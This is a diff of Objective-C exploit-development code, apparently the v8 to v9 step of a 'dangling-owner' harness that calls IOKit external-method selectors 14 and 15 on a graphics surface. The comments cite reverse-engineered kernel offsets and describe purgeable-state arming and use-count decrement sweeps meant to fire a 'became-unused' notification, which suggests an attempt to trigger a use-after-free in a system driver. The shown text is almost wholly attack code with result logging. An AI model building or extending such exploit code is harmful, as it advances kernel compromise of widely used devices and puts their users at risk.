@@ -82,7 +82,7 @@ typedef void (*p199_rel_t)(CFTypeRef);
 typedef void (*p199_ucv_t)(CFTypeRef);
 typedef int  (*p199_ucg_t)(CFTypeRef);
 
-#define P199_BUILD      @"p199-dangling-owner-v8-deccount"
+#define P199_BUILD      @"p199-dangling-owner-v9-purgearm"
 #define P199_N_DANGLE   8
 #define P199_CHURN      64
 
@@ -380,22 +380,39 @@ static CFTypeRef p199_mk_surf(void) {
         if (r == KERN_SUCCESS) anyRegistered = YES;
     }
     if (anyRegistered && s) {
-        /* v8: THE DECREMENT LOOP. The v7 tap: sel-15 kr=0 (the decrement RAN,
-           post-attach, clients[sid] populated) but no notification — decode:
-           the surface is pinned TWICE (the framework's sel-0 create+attach
-           pinned it once; our sel-4 attach pinned it again — the RE: the
-           increment side is the attach pin). Use count 2 -> one decrement
-           -> 1 -> still used -> no became-unused -> no fanout. Loop the
-           decrement (saturating CAS per the RE) and drain after each. */
+        /* v9: THE PURGEABLE-ARM + DIRECTION SWEEP. The v8 tap: sel-15 {sid,0}
+           x6 all kr=0, NO became-unused — the pin-count theory is refuted (or
+           scalar1=0 is the INCREMENT half). The RE's two undecoded pieces:
+           (a) scalar1 picks the CAS half (direction) — {sid,1} untried;
+           (b) sel-14 is the purgeable-state sibling ("Purgeable family
+           INFERRED") and the trigger walk checks purge-inhibit at
+           surface+0x3d2 — a normally-created surface is NONVOLATILE and may
+           need the purgeable arm before became-unused can fire. v9: arm with
+           sel-14 in both states, then interleave sel-15 directions. */
         if (sGetUse) O([NSString stringWithFormat:@"[A] framework use-count (informational): %d", sGetUse(s)]);
+        uint64_t s14[2] = { sid, 0 };
+        uint32_t s14N = 0;
+        kern_return_t k14a = sMethod ? sMethod(conn, 14, s14, 2, NULL, 0, NULL, &s14N, NULL, NULL)
+                                     : (kern_return_t)0xe00002c7;
+        O([NSString stringWithFormat:@"[A] sel-14 {sid=%u, 0} (purgeable arm A) -> kr=%#x", sid, (unsigned)k14a]);
+        uint64_t s14b[2] = { sid, 1 };
+        kern_return_t k14b = sMethod ? sMethod(conn, 14, s14b, 2, NULL, 0, NULL, &s14N, NULL, NULL)
+                                     : (kern_return_t)0xe00002c7;
+        O([NSString stringWithFormat:@"[A] sel-14 {sid=%u, 1} (purgeable arm B) -> kr=%#x", sid, (unsigned)k14b]);
         p199_msg_t m = {0};
         int got = 0;
-        for (int round = 0; round < 6 && !got; round++) {
-            uint64_t dec[2] = { sid, 0 };
-            uint32_t decOutN = 0;
-            kern_return_t kr15 = sMethod ? sMethod(conn, 15, dec, 2, NULL, 0, NULL, &decOutN, NULL, NULL)
-                                         : (kern_return_t)0xe00002c7;
-            O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 0} round %d -> kr=%#x", sid, round, (unsigned)kr15]);
+        for (int round = 0; round < 4 && !got; round++) {
+            uint64_t dec0[2] = { sid, 0 };
+            uint32_t dN = 0;
+            kern_return_t r0 = sMethod ? sMethod(conn, 15, dec0, 2, NULL, 0, NULL, &dN, NULL, NULL)
+                                       : (kern_return_t)0xe00002c7;
+            O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 0} round %d -> kr=%#x", sid, round, (unsigned)r0]);
+            for (int i = 0; i < 2 && !got; i++) got = p199_drain(wp, &m);
+            if (got) break;
+            uint64_t dec1[2] = { sid, 1 };
+            kern_return_t r1 = sMethod ? sMethod(conn, 15, dec1, 2, NULL, 0, NULL, &dN, NULL, NULL)
+                                       : (kern_return_t)0xe00002c7;
+            O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 1} round %d -> kr=%#x", sid, round, (unsigned)r1]);
             for (int i = 0; i < 2 && !got; i++) got = p199_drain(wp, &m);
         }
         for (int i = 0; i < 10 && !got; i++) got = p199_drain(wp, &m);
